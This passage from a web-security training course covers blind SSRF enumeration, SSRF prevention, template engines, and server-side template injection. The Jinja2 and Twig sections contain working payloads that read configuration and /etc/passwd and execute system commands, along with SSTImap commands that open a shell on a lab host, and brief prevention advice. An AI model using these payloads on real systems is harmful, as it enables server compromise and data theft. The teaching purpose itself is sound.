+-----------Made-by-SpyD3r-----------
+</code></pre></div></div></section>
+<section class="lesson" id="section-5" data-section="5"><div class="lesson-kicker">Bagian 05</div><h1>Blind SSRF<a class="anchor" href="#section-5" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>In many real-world SSRF vulnerabilities, the response is not directly displayed to us. These instances are called <code>blind</code> SSRF vulnerabilities because we cannot see the response. As such, all the exploitation vectors discussed in the previous sections are unavailable to us because they rely on our ability to inspect the response. Therefore, the impact of blind SSRF vulnerabilities is generally significantly lower due to the severely restricted exploitation vectors.</p>
+<hr>
+<h2 id="section-5-h2-1" class="anchored">Identifying Blind SSRF</h2>
+<p>The sample web application behaves in the same way as in the previous section. We can confirm the SSRF vulnerability just like we did before by supplying a URL to a system under our control and setting up a <code>netcat</code> listener:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nc -lnvp 8000
+
+listening on [any] 8000 ...
+connect to [172.17.0.1] from (UNKNOWN) [172.17.0.2] 32928
+GET /index.php HTTP/1.1
+Host: 172.17.0.1:8000
+Accept: */*
+</code></pre></div><p>However, if we attempt to point the web application to itself, we can observe that the response does not contain the HTML response of the coerced request. Instead, it simply lets us know that the date is unavailable. Therefore, this is a blind SSRF vulnerability:</p>
+<p><img class="md-image" src="../../assets/media/dd/dde51678edaf9af3.webp" alt="HTTP POST request to /index.php with date parameter; response indicates date is unavailable." width="1552" height="236" loading="lazy" decoding="async" data-full="../../assets/media/dd/dde51678edaf9af3.webp" data-caption="HTTP POST request to /index.php with date parameter; response indicates date is unavailable."></p>
+<hr>
+<h2 id="section-5-h2-2" class="anchored">Exploiting Blind SSRF</h2>
+<p>Exploiting blind SSRF vulnerabilities is generally severely limited compared to non-blind SSRF vulnerabilities.&nbsp;However, depending on the web application's behavior, we&nbsp;might&nbsp;still&nbsp;be able to&nbsp;conduct a (restricted) local&nbsp;port scan&nbsp;of the system,&nbsp;provided the response&nbsp;differs for open and closed ports.&nbsp;In this case, the web application responds with <code>Something went wrong!</code> for closed ports:</p>
+<p><img class="md-image" src="../../assets/media/2f/2f1b6e2b979a5d32.webp" alt="HTTP POST request to /index.php with date parameter; response indicates an error: 'Something went wrong!'" width="1544" height="236" loading="lazy" decoding="async" data-full="../../assets/media/2f/2f1b6e2b979a5d32.webp" data-caption="HTTP POST request to /index.php with date parameter; response indicates an error: 'Something went wrong!'"></p>
+<p>However, if a port is open and responds with a valid HTTP response, we get a different error message:</p>
+<p><img class="md-image" src="../../assets/media/f2/f236e4a7ced85351.webp" alt="HTTP POST request to /index.php with date parameter; response indicates date is unavailable." width="1548" height="235" loading="lazy" decoding="async" data-full="../../assets/media/f2/f236e4a7ced85351.webp" data-caption="HTTP POST request to /index.php with date parameter; response indicates date is unavailable."></p>
+<p>Depending on how the web application catches unexpected errors, we might be unable to identify running services that do not respond with valid HTTP responses. For instance, we are unable to identify the running MySQL service using this technique:</p>
+<p><img class="md-image" src="../../assets/media/60/60a92c4cf8687a02.webp" alt="HTTP POST request to /index.php with date parameter; response indicates an error: 'Something went wrong!'" width="1557" height="243" loading="lazy" decoding="async" data-full="../../assets/media/60/60a92c4cf8687a02.webp" data-caption="HTTP POST request to /index.php with date parameter; response indicates an error: 'Something went wrong!'"></p>
+<p>Furthermore, although we cannot read local files as before, we can still use the same technique to identify existing files on the filesystem. That is because the error message is different for existing and non-existing files, just like it differs for open and closed ports:</p>
+<p><img class="md-image" src="../../assets/media/fb/fb0dc5a6dedbd7d6.webp" alt="HTTP POST request to /index.php with date parameter; response indicates date is unavailable." width="1555" height="230" loading="lazy" decoding="async" data-full="../../assets/media/fb/fb0dc5a6dedbd7d6.webp" data-caption="HTTP POST request to /index.php with date parameter; response indicates date is unavailable."></p>
+<p>For invalid files, the error message is different:</p>
+<p><img class="md-image" src="../../assets/media/3f/3f468de1446b50de.webp" alt="HTTP POST request to /index.php with date parameter; response indicates an error: 'Something went wrong!'" width="1553" height="236" loading="lazy" decoding="async" data-full="../../assets/media/3f/3f468de1446b50de.webp" data-caption="HTTP POST request to /index.php with date parameter; response indicates an error: 'Something went wrong!'"></p>
+<p>While we cannot use blind SSRF vulnerabilities to directly exfiltrate data, as we did in the previous sections, we can employ the discussed techniques to enumerate open ports in the local network or enumerate existing files on the filesystem. This may reveal information about the underlying system architecture that can help prepare subsequent attacks. Keep in mind that even if the web application responds with the same error message for both open and closed ports, we can still interact with the internal network, albeit blindly. Therefore, we can potentially exploit internal web applications by guessing common payloads.</p>
+</div></section>
+<section class="lesson" id="section-6" data-section="6"><div class="lesson-kicker">Bagian 06</div><h1>Preventing SSRF<a class="anchor" href="#section-6" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>After discussing the identification and exploitation of SSRF vulnerabilities, we will now delve into SSRF prevention and mitigation techniques.</p>
+<hr>
+<h2 id="section-6-h2-1" class="anchored">Prevention</h2>
+<p>Mitigations and countermeasures against SSRF vulnerabilities can be implemented at the web application or network layers. If the web application fetches data from a remote host based on user input, proper security measures to prevent SSRF scenarios are crucial.&nbsp;</p>
+<p>The remote origin data is fetched from should be checked against a whitelist to prevent an attacker from coercing the server to make requests against arbitrary origins.&nbsp;A whitelist&nbsp;prevents an attacker from making unintended requests to internal systems.&nbsp;Additionally, the URL scheme and protocol used in the request need to be restricted to prevent attackers from supplying arbitrary protocols.&nbsp;Instead, it should be hardcoded or checked against a whitelist. As with any user input, input sanitization can help prevent unexpected behavior that may lead to SSRF vulnerabilities.&nbsp;</p>
+<p>On the network layer, appropriate firewall rules can prevent outgoing requests to unexpected remote systems. If properly implemented, a restrictive firewall configuration can mitigate SSRF vulnerabilities in the web application by dropping any outgoing requests to potentially interesting target systems. Additionally, network segmentation can prevent attackers from exploiting SSRF vulnerabilities to access internal systems.</p>
+<p>For more details on the SSRF mitigation measures, check out the <a href="https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html" target="_blank" rel="noopener noreferrer">OWASP SSRF Prevention Cheat Sheet</a>.</p>
+</div></section>
+<section class="lesson" id="section-7" data-section="7"><div class="lesson-kicker">Bagian 07</div><h1>Template Engines<a class="anchor" href="#section-7" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>A template engine is software that combines pre-defined templates with dynamically generated data and is often used by web applications to generate dynamic responses. An everyday use case for template engines is a website that utilizes shared headers and footers for all its pages. The template can dynamically add content, but keep the header and footer the same.&nbsp;This&nbsp;avoids duplicate instances of header and footer in different places, reducing complexity and thus enabling better code maintainability. Popular examples of template engines are <a href="https://jinja.palletsprojects.com/en/3.1.x/" target="_blank" rel="noopener noreferrer">Jinja</a> and <a href="https://twig.symfony.com/" target="_blank" rel="noopener noreferrer">Twig</a>.</p>
+<hr>
+<h2 id="section-7-h2-1" class="anchored">Templating</h2>
+<p>Template engines typically require two inputs: a template and a set of values to be inserted into the template. The template can typically be provided as a string or a file and contains pre-defined places where the template engine inserts the dynamically generated values. The values are provided as key-value pairs, allowing the template engine to place the provided value at the location in the template marked with the corresponding key. Generating a string from the input template and input values is referred to as <code>rendering</code>.</p>
+<p>The template syntax depends on the concrete template engine used. For demonstration purposes, we will use the syntax used by the <code>Jinja</code> template engine throughout this section. Consider the following template string:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text"><span class="language-xml">Hello </span><span class="hljs-template-variable">{{ <span class="hljs-name">name</span> }}</span><span class="language-xml">!
+</span></code></pre></div><p>It contains a single variable called <code>name</code>, which is replaced with a dynamic value during rendering. When the template is rendered, the template engine must be provided with a value for the variable <code>name</code>. For instance, if we provide the variable <code>name="vautia"</code> to the rendering function, the template engine will generate the following string:</p>
+<div class="code-block"><div class="code-head"><span>txt</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-txt">Hello vautia!
+</code></pre></div><p>As we can see, the template engine&nbsp;simply&nbsp;replaces the variable in the template with the dynamic value provided to the rendering function.</p>
+<p>While the above is a simplistic example, many modern template engines support more complex operations typically provided by programming languages, such as conditions and loops. For instance, consider the following template string:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text"><span class="hljs-template-tag">{% <span class="hljs-name"><span class="hljs-name">for</span></span> name <span class="hljs-keyword">in</span> names %}</span><span class="language-xml">
+Hello </span><span class="hljs-template-variable">{{ name }}</span><span class="language-xml">!
+</span><span class="hljs-template-tag">{% <span class="hljs-name"><span class="hljs-name">endfor</span></span> %}</span><span class="language-xml">
+</span></code></pre></div><p>The template contains a <code>for-loop</code> that loops over all elements in a variable <code>names</code>. As such, we need to provide the rendering function with an object in the <code>names</code> variable that it can iterate over. For instance, if we pass the function with a list such as <code>names=["vautia", "21y4d", "Pedant"]</code>, the template engine will generate the following string:</p>
+<div class="code-block"><div class="code-head"><span>txt</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-txt">Hello vautia!
+Hello 21y4d!
+Hello Pedant!
+</code></pre></div></div></section>
+<section class="lesson" id="section-8" data-section="8"><div class="lesson-kicker">Bagian 08</div><h1>Introduction to SSTI<a class="anchor" href="#section-8" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>As the name suggests, Server-side Template Injection (SSTI) occurs when an attacker can inject templating code into a template that is later rendered by the server. If an attacker injects malicious code, the server may execute the code during the rendering process, allowing the attacker to take complete control of the server.</p>
+<hr>
+<h2 id="section-8-h2-1" class="anchored">Server-side Template Injection</h2>
+<p>As we have seen in the previous section, the rendering of templates inherently deals with dynamic values provided to the template engine during rendering. Often, these dynamic values are provided by the user. However, template engines can handle user input securely if it is provided as values to the rendering function.&nbsp;That is because template engines insert the values into the corresponding places in the template and do not run any code within the values.&nbsp;On the other hand, SSTI occurs when an attacker can control the template parameter, as template engines run the code provided in the template.</p>
+<p>If templating is implemented correctly, user input is always provided to the rendering function in values and never in the template string. However, SSTI can occur when user input is inserted into the template <strong>before</strong> the rendering function is called on the template. A different instance would be if a web application calls the rendering function on the same template multiple times. If user input is inserted into the output of the first rendering process, it would be considered part of the template string in the second rendering process, potentially resulting in SSTI. Lastly, web applications enabling users to modify or submit existing templates result in an obvious SSTI vulnerability.</p>
+</div></section>
+<section class="lesson" id="section-9" data-section="9"><div class="lesson-kicker">Bagian 09</div><h1>Identifying SSTI<a class="anchor" href="#section-9" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Before exploiting an SSTI vulnerability, it is essential to successfully confirm that the vulnerability is present. Furthermore, we need to identify the template engine the target web application uses, as the exploitation process highly depends on the concrete template engine in use. That is because each template engine uses a slightly different syntax and supports different functions we can use for exploitation purposes.</p>
+<hr>
+<h2 id="section-9-h2-1" class="anchored">Confirming SSTI</h2>
+<p>The process of identifying an SSTI vulnerability is similar to the process of identifying any other injection vulnerability, such as SQL injection. The most effective way is to inject special characters with semantic meaning in template engines and observe the web application's behavior. As such, the following test string is commonly used to provoke an error message in a web application vulnerable to SSTI, as it consists of all special characters that have a particular semantic purpose in popular template engines:</p>
+<div class="code-block"><div class="code-head"><span>txt</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-txt">${{&lt;%[%'"}}%\.
+</code></pre></div><p>Since the above test string should almost certainly violate the template syntax, it should result in an error if the web application is vulnerable to SSTI. This behavior is similar to how injecting a single quote (<code>'</code>) into a web application vulnerable to SQL injection can break an SQL query's syntax, resulting in an SQL error.</p>
+<p>As a practical example, let us examine our sample web application. We can insert a name, which is then reflected on the following page:</p>
+<p><img class="md-image" src="../../assets/media/08/08a8842313968649.webp" alt="Simple Test Server page with a form to enter your name and a submit button." width="939" height="455" loading="lazy" decoding="async" data-full="../../assets/media/08/08a8842313968649.webp" data-caption="Simple Test Server page with a form to enter your name and a submit button."></p>
+<p><img class="md-image" src="../../assets/media/d1/d1ad498a23c7dd2c.webp" alt="Simple Test Server page displaying user name, IP address, and current time." width="943" height="465" loading="lazy" decoding="async" data-full="../../assets/media/d1/d1ad498a23c7dd2c.webp" data-caption="Simple Test Server page displaying user name, IP address, and current time."></p>
+<p>To test for an SSTI vulnerability, we can inject the test string mentioned above. This results in the following response from the web application:</p>
+<p><img class="md-image" src="../../assets/media/b6/b66407bc66f5948a.webp" alt="Internal Server Error: The server encountered an error and cannot complete your request." width="953" height="258" loading="lazy" decoding="async" data-full="../../assets/media/b6/b66407bc66f5948a.webp" data-caption="Internal Server Error: The server encountered an error and cannot complete your request."></p>
+<p>As we can see, the web application throws an error. While this does not confirm that the web application is vulnerable to SSTI, it should increase our suspicion that the parameter might be vulnerable.</p>
+<hr>
+<h2 id="section-9-h2-2" class="anchored">Identifying the Template Engine</h2>
+<p>To successfully exploit an SSTI vulnerability, we first need to determine the template engine used by the web application. We can utilize slight variations in the behavior of different template engines to achieve this. For instance, consider the following commonly used overview containing slight differences in popular template engines:</p>
+<p><img class="md-image" src="../../assets/media/a3/a353ba76f6344f8b.webp" alt="The image is a flowchart showing different template injection payloads and their outcomes." width="1440" height="943" loading="lazy" decoding="async" data-full="../../assets/media/a3/a353ba76f6344f8b.webp" data-caption="The image is a flowchart showing different template injection payloads and their outcomes."></p>
+<p>We will start by injecting the payload <code>${7*7}</code> and follow the diagram from left to right, depending on the result of the injection. Suppose the injection resulted in a successful execution of the injected payload. In that case, we follow the green arrow; otherwise, we follow the red arrow until we arrive at a resulting template engine.</p>
+<p>Injecting the payload <code>${7*7}</code> into our sample web application results in the following behavior:</p>
+<p><img class="md-image" src="../../assets/media/76/7662b788217e1526.webp" alt="Simple Test Server page displaying greeting with code, IP address, and current time." width="936" height="477" loading="lazy" decoding="async" data-full="../../assets/media/76/7662b788217e1526.webp" data-caption="Simple Test Server page displaying greeting with code, IP address, and current time."></p>
+<p>Since the injected payload was not executed, we follow the red arrow and now inject the payload <code>{{7*7}}</code>:</p>
+<p><img class="md-image" src="../../assets/media/22/222b0081a7c6a328.webp" alt="Simple Test Server page displaying greeting 'Hi 49!', IP address, and current time." width="937" height="484" loading="lazy" decoding="async" data-full="../../assets/media/22/222b0081a7c6a328.webp" data-caption="Simple Test Server page displaying greeting 'Hi 49!', IP address, and current time."></p>
+<p>This time, the payload was executed by the template engine. Therefore, we follow the green arrow and inject the payload <code>{{7*'7'}}</code>. The result will enable us to deduce the template engine used by the web application. In Jinja, the result will be <code>7777777</code>, while in Twig, the result will be <code>49</code>.</p>
+</div></section>
+<section class="lesson" id="section-10" data-section="10"><div class="lesson-kicker">Bagian 10</div><h1>Exploiting SSTI - Jinja2<a class="anchor" href="#section-10" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Now that we have seen how to identify the template engine used by a web application vulnerable to SSTI, we will proceed to exploit the vulnerability. In this section, we will assume that we have successfully identified that the web application uses the <code>Jinja</code> template engine. We will only focus on SSTI exploitation and thus assume that SSTI confirmation and template engine identification have already been completed in a previous step.</p>
+<p>Jinja is a template engine commonly used in Python web frameworks such as <code>Flask</code> or <code>Django</code>. This section will focus on a <code>Flask</code> web application. The payloads in other web frameworks might thus be slightly different.</p>
+<p>In our payload, we can freely use any libraries that are already imported by the Python application, either directly or indirectly. Additionally, we may be able to import additional libraries through the use of the <code>import</code> statement.</p>
+<hr>
+<h2 id="section-10-h2-1" class="anchored">Information Disclosure</h2>
+<p>We can exploit the SSTI vulnerability to obtain internal information about the web application, including configuration details and the source code of the web application. For instance, we can obtain the web application's configuration using the following SSTI payload:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text"><span class="hljs-template-variable">{{ <span class="hljs-name">config.items</span>() }}</span><span class="language-xml">
+</span></code></pre></div><p><img class="md-image" src="../../assets/media/2d/2dcc2dfaa2ec4e99.webp" alt="Simple Test Server page displaying server configuration details, IP address, and current time." width="940" height="563" loading="lazy" decoding="async" data-full="../../assets/media/2d/2dcc2dfaa2ec4e99.webp" data-caption="Simple Test Server page displaying server configuration details, IP address, and current time."></p>
+<p>Since this payload dumps the entire web application configuration, including any secret keys used, we can prepare further attacks using the obtained information. We can also execute Python code to obtain information about the web application's source code. We can use the following SSTI payload to dump all available built-in functions:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text">{{ <span class="hljs-literal">self</span>.<span class="hljs-property">__init__</span>.<span class="hljs-property">__globals__</span>.<span class="hljs-property">__builtins__</span> }}
+</code></pre></div><p><img class="md-image" src="../../assets/media/e2/e2342dd659c0e185.webp" alt="Simple Test Server page displaying Python built-in functions and attributes, IP address, and current time." width="931" height="488" loading="lazy" decoding="async" data-full="../../assets/media/e2/e2342dd659c0e185.webp" data-caption="Simple Test Server page displaying Python built-in functions and attributes, IP address, and current time."></p>
+<hr>
+<h2 id="section-10-h2-2" class="anchored">Local File Inclusion (LFI)</h2>
+<p>We can use Python's built-in function <code>open</code> to include a local file. However, we cannot call the function directly; we need to call it from the <code>__builtins__</code> dictionary we dumped earlier. This results in the following payload to include the file <code>/etc/passwd</code>:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text"><span class="hljs-template-variable">{{ <span class="hljs-name">self.__init__.__globals__.__builtins__.open</span>(<span class="hljs-name">"/etc/passwd"</span>).read() }}</span><span class="language-xml">
+</span></code></pre></div><p><img class="md-image" src="../../assets/media/60/60a529136aaba861.webp" alt="Simple Test Server page displaying /etc/passwd content, IP address, and current time." width="940" height="590" loading="lazy" decoding="async" data-full="../../assets/media/60/60a529136aaba861.webp" data-caption="Simple Test Server page displaying /etc/passwd content, IP address, and current time."></p>
+<hr>
+<h2 id="section-10-h2-3" class="anchored">Remote Code Execution (RCE)</h2>
+<p>To achieve remote code execution in Python, we can use functions provided by the <code>os</code> library, such as <code>system</code> or <code>popen</code>. However, if the web application has not already imported this library, we must first import it by calling the built-in function <code>import</code>. This results in the following SSTI payload:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text"><span class="hljs-template-variable">{{ <span class="hljs-name">self.__init__.__globals__.__builtins__.__import__</span>(<span class="hljs-name">'os'</span>).popen(<span class="hljs-name">'id'</span>).read() }}</span><span class="language-xml">
+</span></code></pre></div><p><img class="md-image" src="../../assets/media/23/23aebe6a5f06b083.webp" alt="Simple Test Server page displaying root user details, IP address, and current time." width="939" height="501" loading="lazy" decoding="async" data-full="../../assets/media/23/23aebe6a5f06b083.webp" data-caption="Simple Test Server page displaying root user details, IP address, and current time."></p>
+</div></section>
+<section class="lesson" id="section-11" data-section="11"><div class="lesson-kicker">Bagian 11</div><h1>Exploiting SSTI - Twig<a class="anchor" href="#section-11" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>In this section, we will explore another example of SSTI exploitation. In the previous section, we discussed exploiting SSTI in the <code>Jinja</code> template engine. This section will discuss exploiting SSTI in the <code>Twig</code> template engine. As in the previous section, we will focus solely on SSTI exploitation, assuming that SSTI confirmation and template engine identification have already been completed in a previous step. Twig is a template engine for the PHP programming language.</p>
+<hr>
+<h2 id="section-11-h2-1" class="anchored">Information Disclosure</h2>
+<p>In Twig, we can use the <code>_self</code> keyword to obtain a little information about the current template:</p>
+<div class="code-block"><div class="code-head"><span>twig</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-twig"><span class="hljs-template-variable">{{ _self }}</span><span class="language-xml">
+</span></code></pre></div><p><img class="md-image" src="../../assets/media/5e/5e009105778568a7.webp" alt="Simple Test Server page displaying string template, IP address, and current time." width="938" height="469" loading="lazy" decoding="async" data-full="../../assets/media/5e/5e009105778568a7.webp" data-caption="Simple Test Server page displaying string template, IP address, and current time."></p>
+<p>However, as we can see, the amount of information is limited compared to <code>Jinja</code>.</p>
+<hr>
+<h2 id="section-11-h2-2" class="anchored">Local File Inclusion (LFI)</h2>
+<p>Reading local files (without using the same way as we will use for RCE) is not possible using internal functions directly provided by Twig. However, the PHP web framework <a href="https://symfony.com/" target="_blank" rel="noopener noreferrer">Symfony</a> defines additional Twig filters. One of these filters is <a href="https://symfony.com/doc/current/reference/twig_reference.html#file-excerpt" target="_blank" rel="noopener noreferrer">file_excerpt</a> and can be used to read local files:</p>
+<div class="code-block"><div class="code-head"><span>twig</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-twig"><span class="hljs-template-variable">{{ <span class="hljs-string">"/etc/passwd"</span><span class="hljs-punctuation">|</span><span class="hljs-keyword">file_excerpt</span>(<span class="hljs-number">1</span>,-<span class="hljs-number">1</span>) }}</span><span class="language-xml">
+</span></code></pre></div><p><img class="md-image" src="../../assets/media/60/60a529136aaba861.webp" alt="Simple Test Server page displaying /etc/passwd content, IP address, and current time." width="940" height="590" loading="lazy" decoding="async" data-full="../../assets/media/60/60a529136aaba861.webp" data-caption="Simple Test Server page displaying /etc/passwd content, IP address, and current time."></p>
+<hr>
+<h2 id="section-11-h2-3" class="anchored">Remote Code Execution (RCE)</h2>
+<p>To achieve remote code execution, we can use a PHP built-in function such as <code>system</code>. We can pass an argument to this function by using Twig's <code>filter</code> function, resulting in any of the following SSTI payloads:</p>
+<div class="code-block"><div class="code-head"><span>twig</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-twig"><span class="hljs-template-variable">{{ [<span class="hljs-string">'id'</span>] | filter(<span class="hljs-string">'system'</span>) }}</span><span class="language-xml">
+</span></code></pre></div><p><img class="md-image" src="../../assets/media/8c/8ccc93da0c40e3bb.webp" alt="Simple Test Server page displaying www-data user details, IP address, and current time." width="942" height="495" loading="lazy" decoding="async" data-full="../../assets/media/8c/8ccc93da0c40e3bb.webp" data-caption="Simple Test Server page displaying www-data user details, IP address, and current time."></p>
+<hr>
+<h2 id="section-11-h2-4" class="anchored">Further Remarks</h2>
+<p>This module explored exploiting SSTI in the <code>Jinja</code> and <code>Twig</code> template engines. As we have seen, the syntax of each template engine differs slightly. However, the general idea behind SSTI exploitation remains the same. Therefore, exploiting an SSTI in a template engine the attacker is unfamiliar with is often as simple as becoming familiar with the syntax and supported features of that particular template engine. An attacker can achieve this by reading the documentation of the template engine. However, there are also SSTI cheat sheets that bundle payloads for popular template engines, such as the <a href="https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Server%20Side%20Template%20Injection/README.md" target="_blank" rel="noopener noreferrer">PayloadsAllTheThings SSTI CheatSheet</a>.</p>
+</div></section>
+<section class="lesson" id="section-12" data-section="12"><div class="lesson-kicker">Bagian 12</div><h1>SSTI Tools of the Trade &amp; Preventing SSTI<a class="anchor" href="#section-12" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>This section will showcase tools that can help us identify and exploit SSTI vulnerabilities. Furthermore, we will briefly explore how to prevent these vulnerabilities.</p>
+<hr>
+<h2 id="section-12-h2-1" class="anchored">Tools of the Trade</h2>
+<p>The most popular tool for identifying and exploiting SSTI vulnerabilities is <a href="https://github.com/epinna/tplmap" target="_blank" rel="noopener noreferrer">tplmap</a>. However, tplmap is no longer maintained and runs on the deprecated Python 2 version. Therefore, we will use the more modern <a href="https://github.com/vladko312/SSTImap" target="_blank" rel="noopener noreferrer">SSTImap</a> to aid the SSTI exploitation process. We can run it after cloning the repository and installing the required dependencies:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">git clone https://github.com/vladko312/SSTImap
+
+cd SSTImap
+
+pip3 install -r requirements.txt
+
+python3 sstimap.py&nbsp;
+
+&nbsp; &nbsp;&nbsp;╔══════╦══════╦═══════╗ ▀█▀
+&nbsp; &nbsp;&nbsp;║ ╔════╣ ╔════╩══╗ ╔══╝═╗▀╔═
+&nbsp; &nbsp;&nbsp;║ ╚════╣ ╚════╗ ║ ║ ║{║ _ __ ___ __ _ _ __
+&nbsp; &nbsp;&nbsp;╚════╗ ╠════╗ ║ ║ ║ ║*║ | '_ ` _ \ / _` | '_ \
+&nbsp; &nbsp;&nbsp;╔════╝ ╠════╝ ║ ║ ║ ║}║ | | | | | | (_| | |_) |
+&nbsp; &nbsp;&nbsp;╚══════╩══════╝ ╚═╝ ╚╦╝ |_| |_| |_|\__,_| .__/
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;│ | |
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp;|_|
+[*] Version: 1.2.0
+[*] Author: @vladko312
+[*] Based on Tplmap
+[!] LEGAL DISCLAIMER: Usage of SSTImap for attacking targets without prior mutual consent is illegal.
+It is the end user's responsibility to obey all applicable local, state, and federal laws.
+Developers assume no liability and are not responsible for any misuse or damage caused by this program
+[*] Loaded plugins by categories: languages: 5; engines: 17; legacy_engines: 2
+[*] Loaded request body types: 4
+[-] SSTImap requires target URL (-u, --url), URLs/forms file (--load-urls / --load-forms) or interactive mode (-i, --interactive)
+</code></pre></div><p>To automatically identify any SSTI vulnerabilities, as well as the template engine used by the web application, we need to provide SSTImap with the target URL:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 sstimap.py -u http://172.17.0.2/index.php?name=test
+
+&lt;SNIP&gt;
+
+[+] SSTImap identified the following injection point:
+
+&nbsp;&nbsp;Query parameter: name
+&nbsp;&nbsp;Engine: Twig
+&nbsp;&nbsp;Injection: *
+&nbsp;&nbsp;Context: text
+&nbsp;&nbsp;OS: Linux
+&nbsp;&nbsp;Technique: render
+&nbsp;&nbsp;Capabilities:
+&nbsp; &nbsp;&nbsp;Shell command execution: ok
+&nbsp; &nbsp;&nbsp;Bind and reverse shell: ok
+&nbsp; &nbsp;&nbsp;File write: ok
+&nbsp; &nbsp;&nbsp;File read: ok
+&nbsp; &nbsp;&nbsp;Code evaluation: ok, php code
+</code></pre></div><p>As we can see, SSTImap confirms the SSTI vulnerability and successfully identifies the <code>Twig</code> template engine. It also provides capabilities we can use during exploitation. For instance, we can download a remote file to our local machine using the <code>-D</code> flag:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 sstimap.py -u http://172.17.0.2/index.php?name=test -D '/etc/passwd' './passwd'
+
+&lt;SNIP&gt;
+
+[+] File downloaded correctly
+</code></pre></div><p>Additionally, we can execute a system command using the <code>-S</code> flag:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 sstimap.py -u http://172.17.0.2/index.php?name=test -S id
+
+&lt;SNIP&gt;
+
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+</code></pre></div><p>Alternatively, we can use <code>--os-shell</code> to obtain an interactive shell:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 sstimap.py -u http://172.17.0.2/index.php?name=test --os-shell
+
+&lt;SNIP&gt;
+
+[+] Run commands on the operating system.
+Linux $ id
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+
+Linux $ whoami
+www-data
+</code></pre></div><hr>
+<h2 id="section-12-h2-2" class="anchored">Prevention</h2>
+<p>To prevent SSTI vulnerabilities, we must ensure that user input is never passed to the template engine's rendering function in the template parameter.&nbsp;This&nbsp;can be achieved by carefully going through the different code paths and ensuring that user input is never added to a template before a call to the rendering function.</p>
+<p>Suppose a web application aims to enable users to modify existing templates or upload new ones for business purposes. In that case, it is crucial to implement proper hardening measures to prevent the takeover of the web server.&nbsp;This&nbsp;process can include hardening the template engine by removing potentially dangerous functions that can be used to achieve remote code execution from the execution environment.&nbsp;Removing dangerous functions prevents attackers from using these functions in their payloads. However, this technique is prone to bypasses. A better approach would be to separate the execution environment in which the template engine runs entirely from the web server, for instance, by setting up a separate execution environment such as a Docker container.</p>
+</div></section>
+<section class="lesson" id="section-13" data-section="13"><div class="lesson-kicker">Bagian 13</div><h1>Introduction to SSI Injection<a class="anchor" href="#section-13" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Server-Side Includes (SSI) is a technology that web applications use to create dynamic content on HTML pages. SSI is supported by many popular web servers such as <a href="https://httpd.apache.org/docs/current/howto/ssi.html" target="_blank" rel="noopener noreferrer">Apache</a> and <a href="https://learn.microsoft.com/en-us/iis/configuration/system.webserver/serversideinclude" target="_blank" rel="noopener noreferrer">IIS</a>. The use of SSI can often be inferred from the file extension. Typical file extensions include <code>.shtml</code>, <code>.shtm</code>, and <code>.stm</code>. However, web servers can be configured to support SSI directives in arbitrary file extensions. As such, we cannot conclusively determine whether SSI is used solely based on the file extension.</p>
